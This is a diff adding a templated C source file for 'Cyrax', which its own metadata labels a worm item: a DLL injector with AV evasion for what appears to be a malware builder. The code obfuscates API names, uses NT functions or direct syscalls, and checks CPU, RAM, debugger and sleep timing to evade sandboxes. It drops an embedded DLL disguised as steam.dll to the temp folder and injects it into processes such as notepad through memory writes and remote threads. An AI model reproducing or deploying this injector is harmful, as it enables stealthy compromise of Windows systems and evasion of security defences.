@@ -1,0 +1,522 @@
+#!name##Cyrax
+#!itemType##worm
+#!info##A DLL injector that uses NT functions or syscalls. It hides a DLL file from the PAYLOAD section, which is extracted to the “temp” directory. It uses a new version of the LittleNemo library. It features simple AV evasion mechanisms.
+#!info## It works a little differently than a classic injector: it scans the memory of the target process, searches for a location there, and places the DLL loader.
+#!info## You can set an additional function to run after injection or a startup function for the next module based on the LittleNemo library (to pass the key for launching the payload).
+#!info## The injector takes a list of processes as its target and attempts to inject the DLL until successful. 
+#!lang##c
+#!itemTags##WIN##EXE
+#!wormCompiler##Basic-C
+#!Wprocess##BasicRawMod
+#!reqMod##LittleNemo##NemoDreams##DonkeyKong
+#!inFile##LilNemo_Core_H##little_nemo_core.h
+#!inFile##LilNemo_Core_C##little_nemo_core.c
+#!inFile##Nemo_Bag_H##nemo_bag.h
+#!inFile##Nemo_Bag_C##nemo_bag.c
+#!inFile##Sector_H##sector.h
+#!inFile##Sector_C##sector.c
+#!inFile##Cyrax_H##cyrax.h
+#!Var##CRX_target##mspaint.exe, Mspaint.exe, MsPaint.exe, notepad.exe, Notepad.exe##Names of the processes into which the DLL will be injected.. Separate names with commas ","##str
+#!Var##CRX_key_len##10##Length of encryption key. The key encrypts function names, offsets, etc.##int
+#!Var##CRX_rand##3##An additional parameter that adds randomness to the key, data, random data generation, etc.##int
+#!Var##CRX_syscall##False##Specifies whether the Injector should use dynamically loaded syscalls or NT functions from ntdll for injection. Accepts True and False.##str
+#!Var##CRX_dll##steam.dll##The name the DLL file will have after it is extracted.##str
+#!Var##CRX_ufunc##0##Flag. Specifies whether the loader should call a regular function from the DLL after it has been injected. If you set this flag to “1,” you must specify the function's name in the “CRX_fname” variable. The flag accepts either ‘1’ or ‘0’.##str
+#!Var##CRX_fname##_NULL##The name of the function that will be launched from the DLL immediately after injection.##str
+#!Var##CRX_pnum##2##Anti-Sandbox parameter. The number of processors (cores) below which the injector will not execute the task. If you do not want to use this parameter, set it to ‘0’.##str
+#!Var##CRX_rnum##2100##Anti-Sandbox parameter. The amount of RAM (in megabytes) below which the injector will not function properly. If you do not want to use this parameter, set it to ‘0’##str
+
+#!preRT##_CRXSHADOW##NemoShadow##CRX_rand##CRX_key_len
+
+
+
+{% set _CRX_PROC_LIST = pyTOOL.buildListStr(CRX_target, ",") %}
+
+{% set _CRX_KPART_1 = _CRXSHADOW.showKeyHexPart(0, 1) %}
+{% set _CRX_KPART_2 = _CRXSHADOW.showKeyHexPart(1, 2) %}
+{% set _CRX_KPART_3 = _CRXSHADOW.showKeyHexPart(2, 3) %}
+
+
+{% set _CYRAX_K32 = ["Kernel32.dll", "kernel32.dll", "KERNEL32.dll", "KERNEL32.DLL"] %}
+
+#include "cyrax.h"
+#include "sector.h"
+#include "donkey_kong.h"
+
+
+// -----------------------------------------------------------------------------------------------------------------------------------
+
+
+
+{{ _CRXSHADOW.funcPartData("cyrax_ekey", _CRXSHADOW.showKeyHexPart(3, None, True)) }}
+
+{{ _CRXSHADOW.funcPartData("cyrax_str_key", _CRXSHADOW.showStrKeyHex()) }}
+
+{{_CRXSHADOW.funcRvaExpTab("cyrax_food_RvaExpTab")}}
+
+{{_CRXSHADOW.funcInMemModList("cyrax_food_ModList")}}
+
+{{_CRXSHADOW.shadowList(_CYRAX_K32, "cyrax_food_k32")}}
+
+{{_CRXSHADOW.funcPartData("cyrax_ntdll", _CRXSHADOW.shadowText("ntdll.dll"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_MultiByteToWideChar", _CRXSHADOW.shadowText("MultiByteToWideChar"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_LdrLoadDll", _CRXSHADOW.shadowText("LdrLoadDll"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_CreateToolhelp32Snapshot", _CRXSHADOW.shadowText("CreateToolhelp32Snapshot"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_OpenProcess", _CRXSHADOW.shadowText("OpenProcess"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_Process32First", _CRXSHADOW.shadowText("Process32First"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_Process32Next", _CRXSHADOW.shadowText("Process32Next"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_NtOpenProcess", _CRXSHADOW.shadowText("NtOpenProcess"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_VirtualQueryEx", _CRXSHADOW.shadowText("VirtualQueryEx"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_NtQueryVirtualMemory", _CRXSHADOW.shadowText("NtQueryVirtualMemory"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_NtWriteVirtualMemory", _CRXSHADOW.shadowText("NtWriteVirtualMemory"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_NtProtectVirtualMemory", _CRXSHADOW.shadowText("NtProtectVirtualMemory"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_GetProcAddress", _CRXSHADOW.shadowText("GetProcAddress"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_Sleep", _CRXSHADOW.shadowText("Sleep"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_NtCreateThreadEx", _CRXSHADOW.shadowText("NtCreateThreadEx"))}}
+
+{{_CRXSHADOW.funcPartData("cyrax_GetTempPathA", _CRXSHADOW.shadowText("GetTempPathA"))}}
+
+
+// -----------------------------------------------------------------------------------------------------------------------------------
+
+pNEMO_BACKPACK cyrax_make_bag(void) {
+    pNEMO_BACKPACK bag = nemo_MakeEmptyBag(CYRAX_BALLOC_SIZE, CYRAX_BALLOC_PART_SIZE);
+    bag->UpdateRaw(cyrax_food_RvaExpTab, bag->RAW_rva_exp_tab, bag);
+    bag->UpdateRaw(cyrax_food_ModList, bag->RAW_imem_mod_list, bag);
+    bag->UpdateRaw(cyrax_MultiByteToWideChar, bag->RAW_mbyte2wchar, bag);
+    bag->UpdateRaw(cyrax_LdrLoadDll, bag->RAW_load_ldr, bag);
+    bag->UpdateRaw(cyrax_ntdll, bag->RAW_ntdll, bag);
+    return bag;
+}
+
+static void cyrax_memory_address_clear(pCYRAX_MEMORY_ADDRESS cmem) {
+    free(cmem);
+}
+
+pCYRAX_MEMORY_ADDRESS cyrax_build_empty_mem_addr(void) {
+    pCYRAX_MEMORY_ADDRESS cmem = malloc(sizeof(CYRAX_MEMORY_ADDRESS));
+    memset(cmem, 0, sizeof(CYRAX_MEMORY_ADDRESS));
+    cmem->page_size = CYRAX_MEMORY_ADDRESS_BUFF_SIZE;
+    cmem->Clear = cyrax_memory_address_clear;
+    return cmem;
+}
+
+HANDLE cyrax_open_process(DWORD pid, pNEMO_BACKPACK cyrax) {
+    NTypeNtOpenProcess open_proc = cyrax->GetFuncFFood(cyrax_NtOpenProcess, cyrax->addr_ntdll, cyrax);
+    if (!open_proc) {
+        return 0;
+    }
+    OBJECT_ATTRIBUTES oattr;
+    InitializeObjectAttributes(&oattr, NULL, 0, NULL, NULL);
+    HANDLE hproc;
+    CLIENT_ID cliid;
+    cliid.UniqueProcess = (PVOID)(uintptr_t)pid;
+    cliid.UniqueThread = 0;
+    NTSTATUS op_res;
+    if (cyrax->FLAG_use_syscall == 1) {
+        NDream_ssn_NtOpenProcess = cyrax->GetSyscall(open_proc);
+        op_res = NDream_NtOpenProcess(&hproc, PROCESS_ALL_ACCESS, &oattr, &cliid);
+    }
+    else {
+        op_res = open_proc(&hproc, PROCESS_ALL_ACCESS, &oattr, &cliid);
+    }
+    return hproc;
+}
+
+int cyrax_check_process_name(char *proc_name, pNEMO_FOOD_DATA_LIST plist, pNEMO_BACKPACK cyrax) {
+    char *buff;
+    for (int i=0; i<plist->size; i++) {
+        buff = cyrax->DecodeText2(plist->ptr[i]->data, plist->ptr[i]->e_size, cyrax);
+        if (strcmp(buff, proc_name) == 0) {
+            return 1;
+        }
+    }
+    return 0;
+}
+
+DWORD cyrax_find_proc_pid(NTYPE_FoodListFunc tar_proc, pNEMO_BACKPACK cyrax) {
+    pNEMO_FOOD_DATA_LIST tproc = tar_proc();
+    PROCESSENTRY32 pentry;
+    pentry.dwSize = sizeof(PROCESSENTRY32);
+    NTypeCreateToolhelp32Snapshot cr_snap = cyrax->GetFuncFFood(cyrax_CreateToolhelp32Snapshot, cyrax->addr_k32, cyrax);
+    if (!cr_snap) {
+        goto LABEL_RET_ZERO;
+    }
+    NTypeProcess32First pfirst = cyrax->GetFuncFFood(cyrax_Process32First, cyrax->addr_k32, cyrax);
+    if (!pfirst) {
+        goto LABEL_RET_ZERO;
+    }
+
+    NTypeProcess32Next pnext = cyrax->GetFuncFFood(cyrax_Process32Next, cyrax->addr_k32, cyrax);
+    if (!pnext) {
+        goto LABEL_RET_ZERO;
+    }
+
+    HANDLE hSnapshot = cr_snap(TH32CS_SNAPALL, 0);
+    if (hSnapshot == INVALID_HANDLE_VALUE) {
+        goto LABEL_RET_ZERO;
+    }
+
+    BOOL find_proc = pfirst(hSnapshot, &pentry);
+    while (find_proc) {
+        if (cyrax_check_process_name(pentry.szExeFile, tproc, cyrax) == 1) {
+            DWORD pid = pentry.th32ProcessID;
+            CloseHandle(hSnapshot);
+            return pid;
+        }
+        find_proc = pnext(hSnapshot, &pentry);
+    }
+
+    CloseHandle(hSnapshot);
+
+    LABEL_RET_ZERO:
+        tproc->clear(tproc);
+        return 0;
+}
+
+
+pCYRAX_MEMORY_ADDRESS cyrax_get_process_memory(HANDLE hproc, SIZE_T size_filter, pNEMO_BACKPACK cyrax) {
+    NTypeNtQueryVirtualMemory nquary = cyrax->GetFuncFFood(cyrax_NtQueryVirtualMemory, cyrax->addr_ntdll, cyrax);
+    if (!nquary) {
+        return NULL;
+    }
+    pCYRAX_MEMORY_ADDRESS cmem = cyrax_build_empty_mem_addr();
+    PVOID paddr = 0x0;
+    SIZE_T ret_bytes = 0;
+    MEMORY_BASIC_INFORMATION mem_info = { 0 };
+    //MEMORY_INFORMATION_CLASS MemoryInformationClass;
+    NTSTATUS qresult;
+    if (cyrax->FLAG_use_syscall == 1) {
+        NDream_ssn_NtQueryVirtualMemory = cyrax->GetSyscall(nquary);
+        nquary = NDream_NtQueryVirtualMemory;
+    }
+
+    do {
+        qresult = nquary(hproc, paddr, MemoryBasicInformation, &mem_info, sizeof(MEMORY_BASIC_INFORMATION), &ret_bytes);
+        if (qresult != 0) {
+            break;
+        }
+        paddr = (char*)paddr + mem_info.RegionSize;
+
+        if (mem_info.RegionSize < size_filter) {
+            continue;
+        }
+
+        if (mem_info.AllocationProtect == 0x40) {
+            cmem->page_RWX[cmem->size_RWX] = mem_info.BaseAddress;
+            cmem->size_RWX++;
+            continue;
+        }
+        if (mem_info.AllocationProtect == 0x04) {
+            cmem->page_RW[cmem->size_RW] = mem_info.BaseAddress;
+            cmem->size_RW++;
+            continue;
+        }
+        if (mem_info.AllocationProtect = 0x20) {
+            cmem->page_R[cmem->size_R] = mem_info.BaseAddress;
+            cmem->size_R++;
+            continue;
+        }
+
+    } while ((uintptr_t)paddr < 0x7FFFFFFF0000);
+    return cmem;
+}
+
+NTSTATUS cyrax_write_proc_mem(HANDLE hproc, PVOID addr, PVOID data, SIZE_T data_size, pNEMO_BACKPACK cyrax) {
+    NTypeNtWriteVirtualMemory wmem = cyrax->GetFuncFFood(cyrax_NtWriteVirtualMemory, cyrax->addr_ntdll, cyrax);
+    if (!wmem) {
+        return -1;
+    }
+    if (cyrax->FLAG_use_syscall == 1) {
+        NDream_ssn_NtWriteVirtualMemory = cyrax->GetSyscall(wmem);
+        wmem = NDream_NtWriteVirtualMemory;
+    }
+    SIZE_T bwriten;
+    NTSTATUS result = wmem(hproc, addr, data, data_size, &bwriten);
+    return result;
+}
+
+NTSTATUS cyrax_change_memory_protect(HANDLE hproc, PVOID *address, PSIZE_T region_size, ULONG protect_flag, pNEMO_BACKPACK cyrax) {
+    NTypeNtProtectVirtualMemory mem_pro = cyrax->GetFuncFFood(cyrax_NtProtectVirtualMemory, cyrax->addr_ntdll, cyrax);
+    if (!mem_pro) {
+        return -1;
+    }
+    if (cyrax->FLAG_use_syscall == 1) {
+        NDream_ssn_NtProtectVirtualMemory = cyrax->GetSyscall(mem_pro);
+        mem_pro = NDream_NtProtectVirtualMemory;
+    }
+    DWORD old_prot;
+    NTSTATUS result = mem_pro(hproc, address, region_size, protect_flag, &old_prot);
+    return result;
+
+}
+
+void cyrax_update_payload(pCYRAX_PAYLOAD payload, uint16_t kpart, pNEMO_BACKPACK cyrax) {
+    payload->get_proc = cyrax->GetFuncFFood(cyrax_GetProcAddress, cyrax->addr_k32, cyrax);
+    payload->FLAG_exe_func = CYRAX_PAYLOAD_USE_SECOND_FUNC;
+    payload->FLAG_exe_nemo = CYRAX_PAYLOAD_USE_NEMO_FUNC;
+    if (payload->FLAG_exe_func) {
+        strcpy(payload->func_name, CYRAX_PAYLOAD_FNAME);
+    }
+    if (payload->FLAG_exe_nemo) {
+        strcpy(payload->nemo_func_name, CYRAX_PAYLOAD_NEMO_FUNC);
+    }
+    if (kpart != 0) {
+        payload->key_part = kpart;
+    }
+}
+
+PVOID cyrax_write_proc_data(HANDLE hproc, PVOID mem_addr, SIZE_T mem_reg_size, PVOID *ret_args, PVOID exe_func, SIZE_T exe_func_size, WCHAR *dll_path, uint16_t dll_path_size, uint16_t kpart, pNEMO_BACKPACK cyrax) {
+    CYRAX_PAYLOAD payload = { 0 };
+    payload.ldr = cyrax->addr_load_ldr;
+    //payload.un_str.Buffer = dll_path;
+    payload.un_str.Length = dll_path_size;
+    payload.un_str.MaximumLength = dll_path_size;
+    cyrax_update_payload(&payload, kpart, cyrax);
+    NTSTATUS wresult;
+    wresult = cyrax_write_proc_mem(hproc, mem_addr, dll_path, dll_path_size, cyrax);
+    if (wresult != 0) {
+        return NULL;
+    }
+    payload.un_str.Buffer = mem_addr;
+    PVOID payload_addr = (char*)mem_addr + dll_path_size + CYRAX_MEMORY_PADDING_SIZE;
+    wresult = cyrax_write_proc_mem(hproc, payload_addr, &payload, sizeof(CYRAX_PAYLOAD), cyrax);
+    if (wresult != 0) {
+        return NULL;
+    }
+    PVOID faddr = (char*)payload_addr + sizeof(CYRAX_PAYLOAD) + CYRAX_MEMORY_PADDING_SIZE;
+    wresult = cyrax_write_proc_mem(hproc, faddr, (PVOID)exe_func, exe_func_size, cyrax);
+    if (wresult != 0) {
+        return NULL;
+    }
+    *ret_args = payload_addr;
+    SIZE_T region_size = mem_reg_size;
+    NTSTATUS mprot = cyrax_change_memory_protect(hproc, &mem_addr, &region_size, PAGE_EXECUTE_READWRITE, cyrax);
+    if (mprot != 0) {
+        return NULL;
+    }
+    return faddr;
+
+}
+
+int cyrax_create_rth(HANDLE hproc, PVOID start_func, PVOID fargs, pNEMO_BACKPACK cyrax) {
+    NTypeNtCreateThreadEx crth = cyrax->GetFuncFFood(cyrax_NtCreateThreadEx, cyrax->addr_ntdll, cyrax);
+    if (!crth) {
+        return 0;
+    }
+    if (cyrax->FLAG_use_syscall == 1) {
+        NDream_ssn_NtCreateThreadEx = cyrax->GetSyscall(crth);
+        crth = NDream_NtCreateThreadEx;
+    }
+    HANDLE mth;
+    NTSTATUS result = crth(&mth, THREAD_ALL_ACCESS, 0, hproc, start_func, fargs, 0, 0, 0, 0, 0);
+    if (result != 0) {
+        return 0;
+    }
+    return 1;
+}
+
+int cyrax_start_work(PVOID exe_func, SIZE_T exe_func_size, WCHAR *dll_path, uint16_t dpath_size, uint16_t kpart, NTYPE_FoodListFunc targets, pNEMO_BACKPACK cyrax) {
+
+    if (!cyrax->addr_k32) {
+        cyrax->addr_k32 = cyrax->FindDll(cyrax->RAW_k32->raw, cyrax);
+    }
+    if (!cyrax->addr_ntdll) {
+        cyrax->addr_ntdll = cyrax->FindDll(cyrax->RAW_ntdll->raw, cyrax);
+    }
+    if (!cyrax->addr_load_ldr) {
+        cyrax->addr_load_ldr = cyrax->GetFuncFFood(cyrax_LdrLoadDll, cyrax->addr_ntdll, cyrax);
+    }
+    cyrax->FLAG_use_syscall = CYRAX_USE_SYSCALL;
+    int pause_flag = CYRAX_PROCESS_SCAN_USE_SLEEP;
+    void (*mpause)(DWORD) = NULL;
+    if (pause_flag == 1) {
+        mpause = cyrax->GetFuncFFood(cyrax_Sleep, cyrax->addr_k32, cyrax);
+    }
+    DWORD target_pid = 0;
+    while (target_pid == 0) {
+        target_pid = cyrax_find_proc_pid(targets, cyrax);
+        if (target_pid) {
+            break;
+        }
+        if (pause_flag == 1) {
+            mpause(CYRAX_PROCESS_SCAN_PAUSE * 1000);
+        }
+    }
+    HANDLE tar_proc = cyrax_open_process(target_pid, cyrax);
+    if (!tar_proc) {
+        return 0;
+    }
+    pCYRAX_MEMORY_ADDRESS cmem = cyrax_get_process_memory(tar_proc, CYRAX_MEMORY_TARGET_SIZE, cyrax);
+    PVOID ret_args_addr = NULL;
+    PVOID exe_faddr = NULL;
+    for (int i=0; i<cmem->size_RW; i++) {
+        exe_faddr = cyrax_write_proc_data(tar_proc, cmem->page_RW[i], CYRAX_MEMORY_TARGET_SIZE, &ret_args_addr, exe_func, exe_func_size, dll_path, dpath_size, kpart, cyrax);
+        if (exe_faddr) {
+            int ex_result = cyrax_create_rth(tar_proc, exe_faddr, ret_args_addr, cyrax);
+            if (ex_result == 1) {
+                cmem->Clear(cmem);
+                return 1;
+            }
+        }
+    }
+
+    cmem->Clear(cmem);
+    return 0;
+}
+
+// -----------------------------------------------------------------------------------------------------------------------------------
+
+
+{{ _CRXSHADOW.encodeStrList(_CRX_PROC_LIST, "cyrax_target_proc")}}
+
+// ----------------------------------------------------------------------------------------------------------------------------------------------
+
+{{_DKONG.codeOutput("donkey_key", "dkong_part", "donkey_data")}}
+
+
+// ----------------------------------------------------------------------------------------------------------------------------------------------
+
+void WINAPI cyrax_HelloWorld(pCYRAX_PAYLOAD payload) {
+    payload->ldr(0, 0, &payload->un_str, &payload->hmod);
+    if (payload->FLAG_exe_nemo == 1) {
+        payload->nemo_func = payload->get_proc(payload->hmod, payload->nemo_func_name);
+        payload->nemo_func(payload->key_part);
+    }
+    if (payload->FLAG_exe_func == 1) {
+        payload->std_func = payload->get_proc(payload->hmod, payload->func_name);
+        payload->std_func();
+    }
+    return;
+}
+
+void WINAPI cyrax_HelloWorld_END(void) {
+    return;
+}
+
+char cyrax_fpath_buff[2048];
+// -----------------------------------------------------------------------------------------------------------------------------------
+
+
+
+
+
+int main(void) {
+    pNEMO_BACKPACK sector = sector_build_bag();
+    pNEMO_BACKPACK cyrax = cyrax_make_bag();
+    cyrax->UpdateEkey2(cyrax_ekey, cyrax);
+    cyrax->UpdateStrKey2(cyrax_str_key, cyrax);
+    int cyrax_flag = 5;
+    pDONKEY_KONG_CONF dk_conf = NULL;
+    if (sector_check_debug(sector) != 0) {
+        cyrax->AddKeyPart({{_CRX_KPART_2}} - 20, cyrax);
+        cyrax_flag++;
+    }
+    else {
+        cyrax_flag--;
+    }
+    int cyrax_flag_cpu = CYRAX_CPU_COUNT;
+    int cyrax_flag_ram = CYRAX_RAM_COUNT;
+    int cyrax_flag_fake_load = CYRAX_FAKE_LOADER_FLAG;
+    if (cyrax_flag_cpu > 0) {
+        if (sector_get_proc_count(sector) < cyrax_flag_cpu) {
+            cyrax->AddKeyPart({{_CRX_KPART_1}} - 57, cyrax);
+            cyrax_flag++;
+        }
+        else {
+            cyrax_flag_cpu--;
+        }
+    }
+    if (cyrax_flag_ram > 0) {
+        if (sector_get_memory_mb_info(sector) < cyrax_flag_ram) {
+            cyrax->AddKeyPart({{_CRX_KPART_3}} + 256, cyrax);
+            cyrax_flag++;
+        }
+        else {
+            cyrax_flag--;
+        }
+    }
+    if (sector_malloc_adv() != 0) {
+        cyrax->AddKeyPart({{_CRX_KPART_3}}, cyrax);
+        dk_conf = dkong_make_conf(donkey_data, donkey_data_dk_size, donkey_data_part_size, donkey_key, donkey_key_size);
+        cyrax_flag--;
+    }
+    else {
+        cyrax_flag = cyrax_flag + 4;
+    }
+    if (sector_sleep_attemp(sector, CYRAX_SLEEP_ATEMPT) != 0) {
+        cyrax->AddKeyPart({{_CRX_KPART_2}}, cyrax);
+        cyrax_flag--;
+    }
+    else {
+        cyrax_flag = cyrax_flag + 5;
+    }
+    if (cyrax_flag_fake_load != 0) {
+        if (sector_fake_loader(sector, "superduper.dll") > 0) {
+            cyrax_flag = cyrax_flag + 2;
+        }
+        else {
+            cyrax_flag--;
+        }
+    }
+    if (cyrax_flag < 4) {
+        cyrax->AddKeyPart({{_CRX_KPART_1}}, cyrax);
+        goto LABEL_CRX_OK;
+    }
+    goto LABEL_CRX_NOT;
+
+    
+    LABEL_CRX_OK:
+        cyrax->FindRaw(cyrax_food_k32, cyrax->RAW_k32, cyrax);
+        void *ck32 = cyrax->FindDll(cyrax->RAW_k32->raw, cyrax);
+        NTypeGetTempPathA gtemp = cyrax->GetFuncFFood(cyrax_GetTempPathA, ck32, cyrax);
+        if (!gtemp) {
+            goto LABEL_END;
+        }
+        gtemp(2048, cyrax_fpath_buff);
+        char fname[] = CYRAX_DLL_NAME;
+        strcat(cyrax_fpath_buff, fname);
+        NTypeMultiByteToWideChar mbyte = cyrax->GetFuncFRaw(cyrax->RAW_mbyte2wchar->raw, cyrax->RAW_k32->raw, cyrax);
+        if (!mbyte) {
+            goto LABEL_END;
+        }
+        dk_conf->Process(dk_conf);
+        dk_conf->Unload(cyrax_fpath_buff, dk_conf);
+        uint16_t fpath_w_size = strlen(cyrax_fpath_buff) * sizeof(WCHAR);
+        WCHAR *fpath_w = malloc(fpath_w_size);
+        memset(fpath_w, 0, fpath_w_size);
+        mbyte(65001, 0, cyrax_fpath_buff, -1, fpath_w, fpath_w_size);
+        SIZE_T func_size = (char*)cyrax_HelloWorld_END - (char*)cyrax_HelloWorld;
+        while (1) {
+            int result = cyrax_start_work((PVOID)cyrax_HelloWorld, func_size, fpath_w, fpath_w_size, 0x100, cyrax_target_proc, cyrax);
+            if (result == 1) {
+                break;
+            }
+        }
+
+        goto LABEL_END;
+    
+    LABEL_CRX_NOT:
+        goto LABEL_END;
+
+
+
+    LABEL_END:
+        sector->Clear(sector);
+        cyrax->Clear(cyrax);
+        return 0;
+}
